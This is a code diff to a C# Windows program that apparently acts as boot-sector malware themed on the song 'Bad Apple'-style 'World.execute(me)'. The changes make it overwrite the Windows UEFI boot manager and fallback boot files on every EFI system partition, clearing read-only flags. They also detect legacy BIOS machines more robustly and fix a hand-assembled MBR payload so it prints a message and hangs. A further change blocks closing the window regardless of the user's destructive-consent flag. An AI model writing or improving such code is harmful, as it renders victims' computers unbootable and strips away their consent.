@@ -2443,8 +2443,57 @@ class Me {
         private static bool IsMbrBootMode()
         {
             uint firmwareType;
-            // 1 = FirmwareTypeBios，对应传统 MBR/legacy 引导。
-            return GetFirmwareType(out firmwareType) && firmwareType == 1;
+            try
+            {
+                // 1 = FirmwareTypeBios，对应传统 MBR/legacy 引导。
+                if (GetFirmwareType(out firmwareType))
+                {
+                    return firmwareType == 1;
+                }
+            }
+            catch (EntryPointNotFoundException)
+            {
+                // Windows 7 没有导出 GetFirmwareType，继续用 ESP 辅助判断。
+            }
+            catch (Exception exception)
+            {
+                Debug.WriteLine("GetFirmwareType failed: " + exception.Message);
+            }
+
+            try
+            {
+                return !HasEfiSystemPartitionOnSystemDisk();
+            }
+            catch (Exception exception)
+            {
+                Debug.WriteLine("ESP detection failed: " + exception.Message);
+            }
+
+            // 两种判断都失败时默认按 MBR 写入。
+            return true;
+        }
+
+        private static bool HasEfiSystemPartitionOnSystemDisk()
+        {
+            int systemDisk;
+            if (TryGetSystemDiskNumber(out systemDisk))
+            {
+                foreach (string volumePath in EnumerateVolumePaths())
+                {
+                    int diskNumber;
+                    long startingOffset;
+                    if (TryGetVolumeDiskExtent(volumePath, out diskNumber, out startingOffset) &&
+                        diskNumber == systemDisk &&
+                        IsEfiSystemPartition(diskNumber, startingOffset))
+                    {
+                        return true;
+                    }
+                }
+
+                return false;
+            }
+
+            return FindEfiSystemPartitionVolumes().Count > 0;
         }
 
         private void WriteUefiPayload()
@@ -2462,35 +2511,65 @@ class Me {
                 return;
             }
 
+            List<string> espRoots = FindEfiSystemPartitionVolumes();
+            if (espRoots.Count == 0)
+            {
+                Debug.WriteLine("UEFI ESP not found.");
+                return;
+            }
+
+            bool wroteAny = false;
+            foreach (string espRoot in espRoots)
+            {
+                wroteAny |= WriteUefiPayloadToEsp(espRoot, payload);
+            }
+
+            if (!wroteAny)
+            {
+                Debug.WriteLine("UEFI payload was not written to any ESP.");
+            }
+        }
+
+        private static bool WriteUefiPayloadToEsp(string espRoot, byte[] payload)
+        {
+            string bootManagerFile = Path.Combine(espRoot, @"EFI\Microsoft\Boot\bootmgfw.efi");
+            string fallbackBootFile = Path.Combine(espRoot, @"EFI\Boot\BOOTX64.EFI");
+
+            bool bootManagerWritten = TryOverwriteEfiFile(bootManagerFile, payload);
+            bool fallbackWritten = TryOverwriteEfiFile(fallbackBootFile, payload);
+
+            Debug.WriteLine("bootmgfw.efi written=" + bootManagerWritten +
+                            ", BOOTX64.EFI written=" + fallbackWritten +
+                            ", esp=" + espRoot);
+            return bootManagerWritten || fallbackWritten;
+        }
+
+        private static bool TryOverwriteEfiFile(string path, byte[] payload)
+        {
             try
             {
-                string espRoot = FindEfiSystemPartitionVolume();
-                if (espRoot == null)
+                string directory = Path.GetDirectoryName(path);
+                if (!string.IsNullOrEmpty(directory))
                 {
-                    Debug.WriteLine("UEFI ESP not found.");
-                    return;
+                    Directory.CreateDirectory(directory);
                 }
 
-                string bootManagerDirectory = Path.Combine(espRoot, "EFI", "Microsoft", "Boot");
-                string bootManagerFile = Path.Combine(bootManagerDirectory, "bootmgfw.efi");
-                string fallbackBootDirectory = Path.Combine(espRoot, "EFI", "Boot");
-                string fallbackBootFile = Path.Combine(fallbackBootDirectory, "BOOTX64.EFI");
-
-                // 直接覆写 Windows Boot Manager，不备份；无 bootmgfw.efi 时写回退路径。
-                Directory.CreateDirectory(bootManagerDirectory);
-                if (File.Exists(bootManagerFile))
+                if (File.Exists(path))
                 {
-                    File.WriteAllBytes(bootManagerFile, payload);
-                    Debug.WriteLine("UEFI payload overwrote: " + bootManagerFile);
+                    FileAttributes attributes = File.GetAttributes(path);
+                    if ((attributes & FileAttributes.ReadOnly) != 0)
+                    {
+                        File.SetAttributes(path, attributes & ~FileAttributes.ReadOnly);
+                    }
                 }
 
-                Directory.CreateDirectory(fallbackBootDirectory);
-                File.WriteAllBytes(fallbackBootFile, payload);
-                Debug.WriteLine("UEFI payload written: " + fallbackBootFile);
+                File.WriteAllBytes(path, payload);
+                return true;
             }
             catch (Exception exception)
             {
-                Debug.WriteLine("Unable to write UEFI payload: " + exception.Message);
+                Debug.WriteLine("Failed to write " + path + ": " + exception.Message);
+                return false;
             }
         }
 
@@ -2512,19 +2591,58 @@ class Me {
             }
         }
 
-        private static string FindEfiSystemPartitionVolume()
+        private static List<string> FindEfiSystemPartitionVolumes()
         {
+            List<string> withBootManager = new List<string>();
+            List<string> withFallback = new List<string>();
+            List<string> withEfiDirectory = new List<string>();
+
+            foreach (string volumePath in EnumerateVolumePaths())
+            {
+                if (SafeFileExists(Path.Combine(volumePath, @"EFI\Microsoft\Boot\bootmgfw.efi")))
+                {
+                    withBootManager.Add(volumePath);
+                }
+                else if (SafeFileExists(Path.Combine(volumePath, @"EFI\Boot\BOOTX64.EFI")))
+                {
+                    withFallback.Add(volumePath);
+                }
+                else if (SafeDirectoryExists(Path.Combine(volumePath, "EFI")))
+                {
+                    withEfiDirectory.Add(volumePath);
+                }
+            }
+
+            if (withBootManager.Count > 0)
+            {
+                return withBootManager;
+            }
+
+            if (withFallback.Count > 0)
+            {
+                return withFallback;
+            }
+
+            if (withEfiDirectory.Count > 0)
+            {
+                return withEfiDirectory;
+            }
+
+            return FindEfiSystemPartitionVolumesByLayout();
+        }
+
+        private static List<string> EnumerateVolumePaths()
+        {
+            List<string> volumePaths = new List<string>();
             const uint MaxVolumeNameLength = 1024;
             IntPtr invalidHandleValue = new IntPtr(-1);
-            List<KeyValuePair<string, int>> candidates = new List<KeyValuePair<string, int>>();
-
             StringBuilder volumeName = new StringBuilder((int)MaxVolumeNameLength);
             IntPtr findHandle = FindFirstVolume(volumeName, MaxVolumeNameLength);
             if (findHandle == invalidHandleValue)
             {
                 int error = Marshal.GetLastWin32Error();
                 Debug.WriteLine("FindFirstVolume failed: " + error);
-                return null;
+                return volumePaths;
             }
 
             try
@@ -2532,13 +2650,11 @@ class Me {
                 do
                 {
                     string volumePath = volumeName.ToString();
-                    int diskNumber;
-                    long startingOffset;
-                    if (TryGetVolumeDiskExtent(volumePath, out diskNumber, out startingOffset) &&
-                        IsEfiSystemPartition(diskNumber, startingOffset))
+                    if (!volumePath.EndsWith("\\"))
                     {
-                        candidates.Add(new KeyValuePair<string, int>(volumePath, diskNumber));
+                        volumePath += "\\";
                     }
+                    volumePaths.Add(volumePath);
                 }
                 while (FindNextVolume(findHandle, volumeName, MaxVolumeNameLength));
             }
@@ -2547,34 +2663,48 @@ class Me {
                 FindVolumeClose(findHandle);
             }
 
-            if (candidates.Count == 0)
-            {
-                return null;
-            }
+            return volumePaths;
+        }
 
-            // 优先写 Windows 正在使用的 ESP；没有 Microsoft 目录时退回系统盘上的 ESP。
-            foreach (KeyValuePair<string, int> candidate in candidates)
+        private static bool SafeFileExists(string path)
+        {
+            try
             {
-                string bootManager = Path.Combine(candidate.Key, @"EFI\Microsoft\Boot\bootmgfw.efi");
-                if (File.Exists(bootManager))
+                return File.Exists(path);
+            }
+            catch
+            {
+                return false;
+            }
+        }
+
+        private static bool SafeDirectoryExists(string path)
+        {
+            try
+            {
+                return Directory.Exists(path);
+            }
+            catch
+            {
+                return false;
+            }
+        }
+
+        private static List<string> FindEfiSystemPartitionVolumesByLayout()
+        {
+            List<string> candidates = new List<string>();
+            foreach (string volumePath in EnumerateVolumePaths())
+            {
+                int diskNumber;
+                long startingOffset;
+                if (TryGetVolumeDiskExtent(volumePath, out diskNumber, out startingOffset) &&
+                    IsEfiSystemPartition(diskNumber, startingOffset))
                 {
-                    return candidate.Key;
+                    candidates.Add(volumePath);
                 }
             }
 
-            int systemDisk;
-            if (TryGetSystemDiskNumber(out systemDisk))
-            {
-                foreach (KeyValuePair<string, int> candidate in candidates)
-                {
-                    if (candidate.Value == systemDisk)
-                    {
-                        return candidate.Key;
-                    }
-                }
-            }
-
-            return candidates[0].Key;
+            return candidates;
         }
 
         private static bool TryGetSystemDiskNumber(out int diskNumber)
@@ -2757,7 +2887,6 @@ class Me {
             const uint OPEN_EXISTING = 3;
             const uint FSCTL_LOCK_VOLUME = 0x00090018;
             const uint FSCTL_DISMOUNT_VOLUME = 0x00090020;
-            const uint IOCTL_DISK_UPDATE_PROPERTIES = 0x00070140;
 
             try
             {
@@ -2813,10 +2942,11 @@ class Me {
                 0xB6, 0x00,                                 // mov dh, 0 (row)
                 0xB2, 0x00,                                 // mov dl, 0 (col)
                 0xCD, 0x10,                                 // int 0x10
-                0xBE, 0x34, 0x7C,                           // mov si, line1 (0x7C34)
-                0xE8, 0x06, 0x00,                           // call print_string
-                0xBE, 0x41, 0x7C,                           // mov si, line2 (0x7C41)
-                0xE8, 0x00, 0x00,                           // call print_string
+                0xBE, 0x36, 0x7C,                           // mov si, line1 (0x7C36)
+                0xE8, 0x08, 0x00,                           // call print_string
+                0xBE, 0x43, 0x7C,                           // mov si, line2 (0x7C43)
+                0xE8, 0x02, 0x00,                           // call print_string
+                0xEB, 0xFE,                                 // jmp $ (hang after printing, do not return to BIOS)
                 // print_string:
                 0xAC,                                       // lodsb
                 0x08, 0xC0,                                 // or al, al
@@ -2831,10 +2961,10 @@ class Me {
             byte[] payload = new byte[512];
             int offset = 0;
             Array.Copy(code, 0, payload, offset, code.Length);
-            offset += code.Length;                          // offset = 0x34
+            offset += code.Length;                          // offset = 0x36
             byte[] line1 = Encoding.ASCII.GetBytes("EXECUTION.\r\n");
             Array.Copy(line1, 0, payload, offset, line1.Length);
-            offset += line1.Length + 1;                     // skip implicit null terminator; offset = 0x41
+            offset += line1.Length + 1;                     // skip implicit null terminator; offset = 0x43
             byte[] line2 = Encoding.ASCII.GetBytes("World.execute(me); By Leonxie\r\n");
             Array.Copy(line2, 0, payload, offset, line2.Length);
 
@@ -3198,7 +3328,7 @@ class Me {
 
         protected override void OnClosing(CancelEventArgs e)
         {
-            if (agreeDistructive && !isExiting)
+            if (!isExiting)
             {
                 e.Cancel = true;
             }
